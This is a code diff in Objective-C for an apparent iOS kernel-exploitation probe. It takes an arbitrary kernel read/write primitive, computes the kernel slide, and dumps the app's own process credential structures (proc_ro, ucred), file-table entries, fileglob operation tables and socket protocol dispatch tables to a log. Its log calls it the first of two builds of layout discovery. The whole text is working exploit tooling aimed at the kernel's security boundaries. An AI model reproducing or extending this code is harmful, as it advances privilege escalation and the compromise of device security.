@@ -478,23 +478,47 @@ static void* P1mWorker(void* arg) {
 #include <fcntl.h>
 #include <sys/socket.h>
 #include <sys/stat.h>
+#include <unistd.h>
 
-#import <mach-o/dyld.h>
-#define PAGEVALIAS_PTR (*(uint64_t*)((char*)_dyld_get_image_header(0) + 284160ULL))
+extern uint64_t KRWGetSocketPageAlias(void);
+
+static uint64_t P19Canon39(uint64_t raw) {
+    uint64_t v = raw & 0x7fffffffffULL;
+    if (v & (1ULL << 38)) v |= 0xffffff8000000000ULL;
+    return v;
+}
+static uint64_t P19Low32RT(uint64_t raw) {
+    return 0xfffffff000000000ULL | (raw & 0xffffffffULL);
+}
+
+static void P19DumpTable(const char* tag, uint64_t base, int n, uint64_t kslide) {
+    uint64_t dcLo = 0xfffffff007bac000ULL + kslide;
+    uint64_t dcHi = 0xfffffff00b500000ULL + kslide;
+    for (int k = 0; k < n; k++) {
+        uint64_t raw = TXMP1Read64(base + (uint64_t)k * 8);
+        uint64_t c39 = P19Canon39(raw);
+        uint64_t l32 = P19Low32RT(raw);
+        uint64_t sva39 = (c39 >= dcLo && c39 < dcHi) ? (c39 - kslide) : 0;
+        uint64_t sval = (l32 >= dcLo && l32 < dcHi) ? (l32 - kslide) : 0;
+        TXMP1_LOG(@"%s[%d] off=0x%x raw=%#llx c39=%#llx l32=%#llx sva39=%#llx sval=%#llx",
+                  [NSString stringWithUTF8String:tag], k, k * 8, raw, c39, l32, sva39, sval);
+    }
+}
 
 void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
     void (^finish)(BOOL) = [completion copy];
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
       signal(SIGPIPE, SIG_IGN);
+      P1rInstallTrap();
       NSString* docsDir = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
-      NSString* tracePath = [docsDir stringByAppendingPathComponent:@"txm_trace_1z18.log"];
+      NSString* tracePath = [docsDir stringByAppendingPathComponent:@"txm_trace_1z19.log"];
       gTraceFd = open([tracePath UTF8String], O_WRONLY | O_CREAT | O_TRUNC, 0644);
-      TXMP1_LOG(@"TXMP1 PROBE START v1z18 (read-only fileglob/fileops layout discovery)");
+      TXMP1_LOG(@"TXMP1 PROBE START v1z19 (Build 1 of 2: read-only layout + ucred + fg_ops + pr_usrreqs dump)");
       int st = -1;
       for (int attempt = 0; attempt < 6; attempt++) {
           st = krw_init(^(NSString* line) { TXMP1_LOG(@"krw: %@", line); });
           if (st == KRWStatusOK) break;
-          TXMP1_LOG(@"krw_init attempt %d failed cleanly: %@ - deinit & retry after 3s", attempt, krw_last_error());
+          TXMP1_LOG(@"krw_init attempt %d failed cleanly: %@", attempt, krw_last_error());
           krw_deinit();
           sleep(3);
       }
@@ -505,24 +529,39 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
           return;
       }
       KRWInfo info = krw_info();
-      uint64_t kbase = info.kernelBase;
-      uint64_t kslide = kbase - 0xfffffff007004000ULL;
-      TXMP1_LOG(@"krw ready base=%#llx kslide=%#llx pageAlias=%#llx", kbase, kslide, PAGEVALIAS_PTR);
+      uint64_t kslide = info.kernelSlide;
+      uint64_t pageAlias = KRWGetSocketPageAlias();
+      TXMP1_LOG(@"krw ready info.slide=%#llx info.base=%#llx pageAliasFn=%#llx uid=%d euid=%d",
+                info.kernelSlide, info.kernelBase, pageAlias, getuid(), geteuid());
+
+      NSString* rterr = nil;
+      BOOL rtOk = RCDemoResolveTarget(&rterr);
+      TXMP1_LOG(@"RCDemoResolveTarget ok=%d err=%@", rtOk ? 1 : 0, rterr);
 
       uint64_t selfProc = 0;
       BOOL rpOk = RCDemoResolveProcByPID(getpid(), &selfProc);
       TXMP1_LOG(@"selfProc=%#llx rpOk=%d", selfProc, rpOk ? 1 : 0);
+      if (selfProc) {
+          uint64_t proRaw = TXMP1Read64(selfProc + 0x18);
+          uint64_t proc_ro = P19Canon39(proRaw);
+          TXMP1_LOG(@"proc_ro raw=%#llx c39=%#llx", proRaw, proc_ro);
+          P19DumpTable("PROC_RO", proc_ro, 13, kslide);
+          uint64_t ucRaw = TXMP1Read64(proc_ro + 0x30);
+          uint64_t ucSelf = P19Canon39(ucRaw);
+          TXMP1_LOG(@"ucSelf raw=%#llx c39=%#llx", ucRaw, ucSelf);
+          P19DumpTable("UCRED", ucSelf, 18, kslide);
+      }
 
-      // Open a normal file read-only and a socket to inspect two fileglob instances
       int fdFile = open("/etc/hosts", O_RDONLY);
+      if (fdFile < 0) fdFile = open("/tmp/term_fg_probe.txt", O_CREAT | O_RDWR, 0644);
       int fdSock = socket(AF_INET, SOCK_STREAM, 0);
       TXMP1_LOG(@"test fds: file fd=%d sock fd=%d", fdFile, fdSock);
 
       uint64_t fileTable = 0;
-      if (selfProc && RCDemoReadPointer(selfProc + 0xf8, &fileTable)) {
-          TXMP1_LOG(@"fileTable(p_fd)=%#llx", fileTable);
-      } else {
-          TXMP1_LOG(@"fileTable decode fail");
+      if (selfProc) {
+          uint64_t ftRaw = TXMP1Read64(selfProc + 0xf8);
+          fileTable = P19Canon39(ftRaw);
+          TXMP1_LOG(@"fileTable raw=%#llx c39=%#llx", ftRaw, fileTable);
       }
 
       int fds[2] = {fdFile, fdSock};
@@ -530,34 +569,63 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
           int fd = fds[t];
           if (fd < 0 || !fileTable) continue;
           uint64_t fpRaw = TXMP1Read64(fileTable + (uint64_t)fd * 8);
-          uint64_t fileproc = RCDemoPointerForAccess(fpRaw);
-          uint64_t fgRaw = TXMP1Read64(fileproc + 0x10);
-          uint64_t fileglob = RCDemoPointerForAccess(fgRaw);
-          TXMP1_LOG(@"FD %d: fpRaw=%#llx fileproc=%#llx fgRaw=%#llx fileglob=%#llx", fd, fpRaw, fileproc, fgRaw, fileglob);
-          if (!fileglob || (fileglob >> 40) != 0xffffff) continue;
-          uint8_t fgBuf[0x80];
-          if (TXMP1Read(fileglob, fgBuf, sizeof(fgBuf))) {
-              for (int off = 0; off < 0x80; off += 8) {
-                  uint64_t v = 0; memcpy(&v, fgBuf + off, 8);
-                  uint64_t dec = RCDemoPointerForAccess(v);
-                  uint64_t dcLo = 0xfffffff007bac000ULL + kslide;
-                  uint64_t dcHi = 0xfffffff0080e8000ULL + kslide;
-                  if (dec >= dcLo && dec < dcHi) {
-                      TXMP1_LOG(@"FG %d +0x%x = %#llx (dec=%#llx in __DATA_CONST -> CANDIDATE fg_ops!)", fd, off, v, dec);
-                      // Dump 12 qwords of ops table and decode function VAs
-                      for (int k = 0; k < 12; k++) {
-                          uint64_t entry = TXMP1Read64(dec + k * 8);
-                          uint64_t fva = RCDemoPointerForAccess(entry);
-                          TXMP1_LOG(@"OPS[%d] slot +0x%x raw=%#llx dec=%#llx static_sva=%#llx", k, k*8, entry, fva, fva - kslide);
+          uint64_t fp = P19Canon39(fpRaw);
+          uint64_t fgRaw = fp ? TXMP1Read64(fp + 0x10) : 0;
+          uint64_t fg = P19Canon39(fgRaw);
+          TXMP1_LOG(@"FD %d: fpRaw=%#llx fp=%#llx fgRaw=%#llx fg=%#llx", fd, fpRaw, fp, fgRaw, fg);
+          if (fg) {
+              P19DumpTable("FG", fg, 16, kslide);
+              uint64_t dcLo = 0xfffffff007bac000ULL + kslide;
+              uint64_t dcHi = 0xfffffff0080e8000ULL + kslide;
+              for (int off = 0; off < 0x78; off += 8) {
+                  uint64_t raw = TXMP1Read64(fg + off);
+                  uint64_t cands[2] = {P19Canon39(raw), P19Low32RT(raw)};
+                  for (int ci = 0; ci < 2; ci++) {
+                      uint64_t c = cands[ci];
+                      if (c >= dcLo && c < dcHi) {
+                          TXMP1_LOG(@"FG_OPS_CAND fd=%d fgOff=0x%x via=%d rt=%#llx static=%#llx", fd, off, ci, c, c - kslide);
+                          char tag[64];
+                          snprintf(tag, sizeof(tag), "OPS_fd%d_fgoff%x_c%d", fd, off, ci);
+                          P19DumpTable(tag, c, 16, kslide);
                       }
                   }
               }
-              TXMP1_LOG(@"FGDUMP %d full128=%@", fd, [NSData dataWithBytes:fgBuf length:0x80]);
+              uint64_t soRaw = TXMP1Read64(fg + 0x38);
+              uint64_t so = P19Canon39(soRaw);
+              TXMP1_LOG(@"SO_CAND fd=%d raw=%#llx so=%#llx", fd, soRaw, so);
+              if (so && t == 1) {
+                  P19DumpTable("SO", so, 24, kslide);
+                  uint64_t sopRaw = TXMP1Read64(so + 0x20);
+                  uint64_t sop = P19Canon39(sopRaw);
+                  uint64_t sopL32 = P19Low32RT(sopRaw);
+                  TXMP1_LOG(@"SOPROTO raw=%#llx c39=%#llx l32=%#llx", sopRaw, sop, sopL32);
+                  uint64_t dcLo = 0xfffffff007bac000ULL + kslide;
+                  uint64_t dcHi = 0xfffffff00b500000ULL + kslide;
+                  uint64_t sopUse = (sop >= dcLo && sop < dcHi) ? sop : ((sopL32 >= dcLo && sopL32 < dcHi) ? sopL32 : sop);
+                  if (sopUse) {
+                      P19DumpTable("SOP", sopUse, 20, kslide);
+                      uint64_t pruRaw = TXMP1Read64(sopUse + 0x48);
+                      uint64_t pru = P19Canon39(pruRaw);
+                      uint64_t pruL32 = P19Low32RT(pruRaw);
+                      TXMP1_LOG(@"PRU raw=%#llx c39=%#llx l32=%#llx static39=%#llx staticl32=%#llx",
+                                pruRaw, pru, pruL32, pru - kslide, pruL32 - kslide);
+                      if (pru) P19DumpTable("PRU39", pru, 32, kslide);
+                      if (pruL32 != pru) P19DumpTable("PRUL32", pruL32, 32, kslide);
+                  }
+              }
           }
       }
 
+      if (fdFile >= 0) close(fdFile);
+      if (fdSock >= 0) close(fdSock);
+
+      if (krw_duo_worker_io_quarantined()) {
+          TXMP1_LOG(@"worker IO quarantined - parking without deinit");
+          for (;;) sleep(3600);
+      }
       int ds = krw_deinit();
-      TXMP1_LOG(@"TXMP1 DONE krw_deinit=%d v1z18 complete", ds);
+      TXMP1_LOG(@"TXMP1 DONE krw_deinit=%d v1z19 complete", ds);
+      if (gTraceFd >= 0) { close(gTraceFd); gTraceFd = -1; }
       finish(ds == KRWStatusOK);
     });
 }
